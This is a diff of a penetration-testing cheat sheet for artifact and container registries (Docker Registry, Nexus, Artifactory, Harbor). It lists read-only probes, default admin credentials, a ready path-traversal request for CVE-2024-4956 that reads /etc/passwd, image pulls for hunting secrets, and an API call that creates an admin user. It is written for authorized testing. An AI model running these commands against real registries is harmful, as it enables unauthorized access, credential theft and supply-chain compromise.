@@ -1,27 +1,39 @@
 ---
 service: artifact
 title: Artifact / Package / Container Registries
-ports: 5000, 8081, 8082, 443
+ports: 5000, 443, 8081, 8082, 8443, 9443
 aliases: docker-registry, nexus, artifactory, harbor
 ---
 
 # Artifact registries — quick wins
 
-**When you see it:** a Docker Registry v2 (`/v2/_catalog`), Nexus, Artifactory, or Harbor
-endpoint answering unauthenticated — registries hold build artifacts, container images, and
-CI credentials, and default admin creds are common. aranum probes read-side only (status /
-catalog); pulls and writes are out of scope.
+**When you see it:** a Docker Registry v2 presence probe, Nexus status/banner, Artifactory
+version, or Harbor system-info endpoint answering unauthenticated — registries hold build
+artifacts, container images, and CI credentials, and default admin creds are common.
+`enum-artifact.sh` probes `/v2/` **presence** (not `_catalog`), Nexus status + `Server:`
+banner, Artifactory `/api/system/version`, and Harbor `/api/v2.0/systeminfo` — all read-only,
+no pulls, no writes. Ports 443/8443/9443 are treated as HTTPS-only; everything else is tried
+with both schemes.
 
 > Authorized testing only. Triage is read-only; steps marked ✏️ pull/download or write to
 > the registry — get sign-off before pulling images or pushing layers.
 
 ## Triage (read-only)
 ```sh
-curl -sk https://H:5000/v2/                         # Docker Registry v2 (200/401 = present)
-curl -sk https://H:5000/v2/_catalog                 # unauth repository catalog
-curl -sk http://H:8081/service/rest/v1/status       # Nexus status + edition
-curl -sk http://H:8081/artifactory/api/system/version   # Artifactory version
-curl -sk https://H/api/v2.0/systeminfo              # Harbor version + auth mode
+# Docker Registry v2: "present" = HTTP 200 **and** Docker-Distribution-API-Version
+# response header. Status alone is not enough; a 200 on /v2/ without that header
+# is a reverse proxy, not a registry.
+curl -skI https://H:5000/v2/ | grep -i 'docker-distribution-api-version'
+# If the registry is present, THEN ask for the catalog (dispatcher never does):
+curl -sk https://H:5000/v2/_catalog
+# Nexus 3.x: /status returns JSON on older builds, HTTP 200 **empty body** on 3.99.2+.
+# Always inspect the response headers too — Nexus emits `Server: Nexus/<version>`
+# on every response regardless of auth or endpoint, so the banner is the
+# version-of-record when the body is empty.
+curl -skD - http://H:8081/service/rest/v1/status -o /dev/null | grep -i '^Server:'
+# Artifactory / Harbor version endpoints:
+curl -sk http://H:8081/artifactory/api/system/version
+curl -sk https://H/api/v2.0/systeminfo
 ```
 
 ## Quick wins
@@ -30,20 +42,34 @@ curl -sk https://H/api/v2.0/systeminfo              # Harbor version + auth mode
 ```sh
 curl -sk https://H:5000/v2/_catalog
 curl -sk https://H:5000/v2/REPO/tags/list
+# Per-repo: confirm a tag is pullable before launching docker pull on a heavy image.
+curl -sk https://H:5000/v2/REPO/manifests/TAG
 # pull + inspect a layer for secrets:
 docker pull H:5000/REPO:TAG && docker save H:5000/REPO:TAG -o img.tar
 ```
-*Why:* an anonymous `_catalog` means you can pull every image; layers routinely embed `.env`,
-cloud tokens, and source. `push` capability = supply-chain compromise.
+*Why:* an anonymous `_catalog` **reveals repository names**; it does NOT by itself prove
+pull authorisation — catalog, tag, manifest, and blob permissions can be scoped
+independently per repo. Verify tag and manifest reachability per repository before
+assuming every image is pullable. Layers routinely embed `.env`, cloud tokens, and source;
+`push` capability = supply-chain compromise.
 
-### Nexus default creds / CVE pivot ✏️
+### Nexus — recover version before you pick a CVE ✏️
 ```sh
+# 1. If /service/rest/v1/status returned empty 200, read the banner:
+grep -i '^Server:' "$OUT/<ip>/nexus_<scheme>_<port>.headers"
+# → Server: Nexus/3.99.2-01 (COMMUNITY)
+# 2. Compare that version against CVE-2024-4956 (unauth file read, Nexus 3.x < 3.68.1)
+#    and CVE-2019-7238 (unauth RCE, Nexus 3 < 3.15).
 curl -sk -u admin:admin123 http://H:8081/service/rest/v1/status/check
-# path traversal read (Nexus 3.x < 3.68.1):  CVE-2024-4956
-curl -sk "http://H:8081/%2F%2F%2F%2F%2F%2F..%2f..%2f..%2f..%2fetc%2fpasswd"
+# 3. Only if the version is in range:
+curl -sk "http://H:8081/%2F%2F%2F%2F%2F%2F..%2f..%2f..%2f..%2fetc%2fpasswd"   # CVE-2024-4956
 ```
-*Why:* Nexus ships `admin:admin123`; CVE-2024-4956 gives unauth arbitrary file read, and
-CVE-2019-7238 (Nexus 3 < 3.15) is unauth RCE via the components API.
+*Why:* Nexus 3.99.2 returns HTTP 200 with an empty body on `/status`, so the status call alone
+tells you nothing about which CVEs are in scope. The dispatcher's banner fallback already
+captured the version — read `nexus_<scheme>_<port>.headers` **before** firing default-cred checks
+or launching CVE-2024-4956, or you'll burn noise on a patched 3.68.x+ install. `admin:admin123`
+is the shipped Nexus default; CVE-2024-4956 is unauth arbitrary file read; CVE-2019-7238
+(Nexus 3 < 3.15) is unauth RCE via the components API.
 
 ### Artifactory default admin ✏️
 ```sh
@@ -61,7 +87,25 @@ curl -sk -XPOST -H "Content-Type: application/json" https://H/api/users \
 own admin and take the registry.
 
 ## aranum helpers
-- `aranumtoolkit/network/enum-artifact.sh` — dispatcher (Registry v2 / Nexus / Artifactory / Harbor status + catalog, read-only).
+- `aranumtoolkit/network/enum-artifact.sh` — read-only HTTP probes via `curl` only
+  (the auto-synced capabilities block lists `docker` and `host` because other
+  dispatchers in the same sync source use them; this one shells out to `curl`
+  only). For each target the dispatcher writes separate per-probe artifacts under
+  `$OUT/$ip/`:
+  - `registry_<scheme>_<port>.{headers,body}` — Docker Registry v2 `/v2/` probe.
+    Hit **only** when the response carries `Docker-Distribution-API-Version`;
+    "UNAUTH catalog surface" is inferred from a 200 on `/v2/` and does not by
+    itself establish catalog or repository-pull authorisation.
+  - `nexus_<scheme>_<port>.{headers,json}` — Nexus `/service/rest/v1/status`.
+    JSON-body hit wins when both `"version"` and `"edition"` are present;
+    otherwise the `Server: Nexus/<version>` banner fallback fires (observed on
+    Nexus 3.99.2).
+  - `artifactory_<scheme>_<port>.{headers,json}` — JFrog `/artifactory/api/system/version`.
+  - `harbor_<scheme>_<port>.{headers,json}` — Harbor `/api/v2.0/systeminfo`.
+  Scheme selection: `443`, `8443`, and `9443` are HTTPS-only; everything else
+  is tried both over `http` and `https`. The dispatcher never pulls, never
+  writes, and never attempts the Nexus CVE-2024-4956 traversal — those are
+  operator follow-ups.
 
 ## Gotchas
 - Registry v2 401 means auth is required, but token realms are often misconfigured — check `Www-Authenticate` and try anonymous token issuance.
